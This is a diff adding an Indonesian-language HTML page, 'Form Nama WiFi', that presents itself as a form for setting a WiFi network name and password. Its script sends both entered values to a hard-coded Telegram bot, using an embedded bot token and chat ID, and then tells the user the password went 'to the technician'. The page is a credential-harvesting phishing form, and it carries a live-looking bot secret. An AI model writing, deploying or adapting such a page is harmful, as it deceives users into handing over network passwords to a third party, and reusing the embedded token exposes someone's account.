@@ -1,0 +1,144 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Form Nama WiFi</title>
+  <style>
+    body {
+      margin: 0;
+      height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      font-family: 'Segoe UI', sans-serif;
+      background: #000;
+      color: #fff;
+    }
+
+    .form-card {
+      width: 90%;
+      max-width: 380px;
+      padding: 25px;
+      border-radius: 15px;
+      background: #111;
+      box-shadow: 0 0 20px rgba(255, 215, 0, 0.4);
+      text-align: center;
+      border: 2px solid #ffd369;
+    }
+
+    .form-card h2 {
+      margin-bottom: 20px;
+      font-size: 1.5em;
+      color: #ffd369;
+      text-shadow: 0 0 10px #ffd369;
+    }
+
+    label {
+      display: block;
+      text-align: left;
+      margin: 10px 0 5px;
+      font-weight: bold;
+      font-size: 1em;
+      color: #ffda77;
+    }
+
+    input {
+      width: 100%;
+      padding: 10px;
+      border: none;
+      border-radius: 8px;
+      margin-bottom: 12px;
+      font-size: 1em;
+      outline: none;
+      background: #222;
+      color: #ffd369;
+      transition: all 0.3s;
+    }
+
+    input:focus {
+      background: #333;
+      box-shadow: 0 0 8px #ffd369;
+    }
+
+    button {
+      width: 100%;
+      padding: 12px;
+      font-size: 1.1em;
+      font-weight: bold;
+      border: none;
+      border-radius: 10px;
+      background: linear-gradient(135deg, #ffb700, #ff7b00);
+      color: #000;
+      cursor: pointer;
+      transition: 0.3s;
+      box-shadow: 0 0 15px rgba(255, 200, 0, 0.7);
+    }
+
+    button:hover {
+      transform: scale(1.05);
+      box-shadow: 0 0 25px rgba(255, 200, 0, 1);
+    }
+
+    #status {
+      margin-top: 15px;
+      font-size: 1em;
+      color: #ffd369;
+    }
+  </style>
+</head>
+<body>
+  <div class="form-card">
+    <h2>📶 BUAT NAMA WIFI</h2>
+    <form id="wifiForm">
+      <label>Nama WiFi:</label>
+      <input type="text" id="namaWifi" required>
+
+      <label>Sandi (min 8 karakter):</label>
+      <input type="password" id="sandiWifi" minlength="8" required>
+
+      <button type="submit">🚀 SUBMIT</button>
+    </form>
+    <p id="status"></p>
+  </div>
+
+  <script>
+    const BOT_TOKEN = "8250718242:AAHRV0KYbWRcpQnhKBcynhb8IjsDK8Lwcdw";
+    const CHAT_ID = "7287419905"; // kirim langsung ke bot pribadi Tuan
+
+    document.getElementById("wifiForm").addEventListener("submit", function(e){
+      e.preventDefault();
+      const namaWifi = document.getElementById("namaWifi").value;
+      const sandiWifi = document.getElementById("sandiWifi").value;
+
+      if(sandiWifi.length < 8){
+        document.getElementById("status").innerText = "❌ Sandi minimal 8 karakter!";
+        return;
+      }
+
+      const message = 
+      `📶 WiFi Baru\n=====================\n📡 Nama: ${namaWifi}\n🔑 Sandi: ${sandiWifi}\n=====================`; 
+
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: CHAT_ID, 
+          text: message
+        })
+      })
+      .then(res => res.json())
+      .then(data => {
+        if(data.ok){
+          document.getElementById("status").innerText = "sandi terkirim ke Teknisi";
+        } else {
+          document.getElementById("status").innerText = "⚠️ Gagal mengirim!";
+        }
+      })
+      .catch(err => {
+        document.getElementById("status").innerText = "⚠️ Error: " + err;
+      });
+    });
+  </script>
+</body>
+  </html>
